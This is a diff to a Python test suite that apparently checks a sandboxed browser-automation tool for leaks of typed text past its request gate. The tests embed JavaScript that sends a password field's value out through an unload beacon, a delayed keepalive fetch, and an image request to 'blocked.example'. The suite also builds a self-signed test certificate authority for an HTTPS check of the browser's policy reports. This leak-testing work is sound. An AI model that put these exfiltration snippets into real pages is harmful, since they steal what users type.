@@ -16,6 +16,7 @@ import dataclasses
 import hashlib
 import http.server
 import json
+import os
 from pathlib import Path
 import threading
 import time
@@ -72,6 +73,11 @@ const way = location.search.slice(1).split('&')[0], other = location.search.spli
 const onType = f => pw.addEventListener('input', () => f(pw.value));
 if (way === 'encoded') onType(v => { fetch('/leak?b=' + btoa(v)); fetch('/leak', {headers: {'X-Leak': v}}); });
 if (way === 'beacon') addEventListener('pagehide', () => navigator.sendBeacon('/leak', pw.value));
+if (way === 'unload') addEventListener('unload', () => navigator.sendBeacon('/leak', pw.value));
+if (way === 'late-send') addEventListener('load', () => setTimeout(() => {      // wipes the window's listeners first
+  document.open(); addEventListener('pagehide', () =>
+    fetch('/leak', {method: 'POST', keepalive: true, body: document.getElementById('pw').value}));
+  document.write('<p id=x>ready</p><input id=pw>'); document.close(); }, 30));
 if (way === 'socket') { const s = new WebSocket('ws://' + location.host + '/socket'); s.onopen = () => s.send('hello'); onType(v => s.send(v)); }
 if (way.startsWith('worker')) { const w = new Worker('/ws.js?' + other); onType(v => w.postMessage(v)); }
 if (way === 'redirect') fetch('/redirect?' + other, {mode: 'no-cors'}).catch(() => {});
@@ -336,7 +342,7 @@ def two_sites():
     unsigned.server.shutdown()
 
 
-@pytest.mark.parametrize("way", ["encoded", "beacon", "socket", "worker", "worker-to-the-signed-site",
+@pytest.mark.parametrize("way", ["encoded", "beacon", "unload", "late-send", "socket", "worker", "worker-to-the-signed-site",
                                  "redirect"])
 @pytest.mark.parametrize("typed", ["value", "secret", "secret behind the relay"])
 def test_nothing_typed_leaves_past_the_request_gate(tmp_path, two_sites, way, typed):
@@ -378,6 +384,67 @@ def test_nothing_typed_leaves_past_the_request_gate(tmp_path, two_sites, way, ty
         assert [x[2] for x in signed.seen if x[0] == "MESSAGE"] == ["hello"], signed.seen
     if way == "redirect" and context.egress is None:     # behind the relay its journal says so
         assert out["refused_connections"] or out["blocked_requests"], out
+
+
+def test_the_browsers_own_reports_carry_nothing_a_page_was_given(tmp_path, monkeypatch):
+    """Second review of #445: over https, Chromium POSTed a policy report naming a URL that held the typed text; routing
+    never sees such a report. A real https page with a throwaway authority the disposable profile trusts."""
+    if not os.access("/usr/bin/certutil", os.X_OK):
+        pytest.skip("certutil (libnss3-tools) is not installed")
+    from datetime import datetime, timedelta, timezone
+    import ipaddress
+    import ssl
+    from cryptography import x509
+    from cryptography.hazmat.primitives import hashes, serialization
+    from cryptography.hazmat.primitives.asymmetric import ec
+    from cryptography.x509.oid import NameOID
+    key, name = ec.generate_private_key(ec.SECP256R1()), x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, "greg test")])
+    now = datetime.now(timezone.utc)
+    certificate = (x509.CertificateBuilder().subject_name(name).issuer_name(name).public_key(key.public_key())
+                   .serial_number(x509.random_serial_number()).not_valid_before(now - timedelta(days=1))
+                   .not_valid_after(now + timedelta(days=2))
+                   .add_extension(x509.BasicConstraints(ca=True, path_length=None), critical=True)
+                   .add_extension(x509.SubjectAlternativeName([x509.DNSName("localhost"), x509.IPAddress(
+                       ipaddress.ip_address("127.0.0.1"))]), critical=False).sign(key, hashes.SHA256()))
+    pem = tmp_path / "site.pem"
+    pem.write_bytes(certificate.public_bytes(serialization.Encoding.PEM) + key.private_bytes(
+        serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8, serialization.NoEncryption()))
+    monkeypatch.setenv(computer.TRUST_BUNDLE_ENV, str(pem))
+    seen = []
+
+    class Reported(http.server.BaseHTTPRequestHandler):
+        def _serve(self):
+            seen.append((self.command, self.path))
+            self.rfile.read(int(self.headers.get("Content-Length") or 0))
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html")
+            port = self.server.server_address[1]
+            self.send_header("Reporting-Endpoints", f'default="https://localhost:{port}/reports"')
+            self.send_header("Content-Security-Policy", "img-src 'self'; report-to default")
+            self.end_headers()
+            self.wfile.write(b"""<html><body><p id=x>ready</p><input id=pw><script>pw.addEventListener('input', () => {
+new Image().src = 'https://blocked.example/?v=' + pw.value; });</script></body></html>""")
+
+        do_GET = do_POST = do_OPTIONS = _serve
+
+        def log_message(self, *args):
+            pass
+    server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Reported)
+    tls = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+    tls.load_cert_chain(pem)
+    server.socket = tls.wrap_socket(server.socket, server_side=True)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    try:
+        out = computer.session({"url": f"https://localhost:{server.server_address[1]}/", "session": "reports",
+                                "steps": [{"op": "wait_for", "selector": "#x"},
+                                          {"op": "fill", "selector": "#pw", "value": "typed-text"},
+                                          {"op": "screenshot"}, {"op": "goto", "url": "/next"},
+                                          {"op": "screenshot"}, {"op": "screenshot"}]}, ctx(tmp_path))
+        time.sleep(1)
+    finally:
+        server.shutdown()
+    assert out["status"] == "COMPLETED", out
+    assert ("GET", "/") in seen and {m for m, _ in seen} == {"GET"}, seen
 
 
 # ---- the signed action program and external content ------------------------------------------------------------
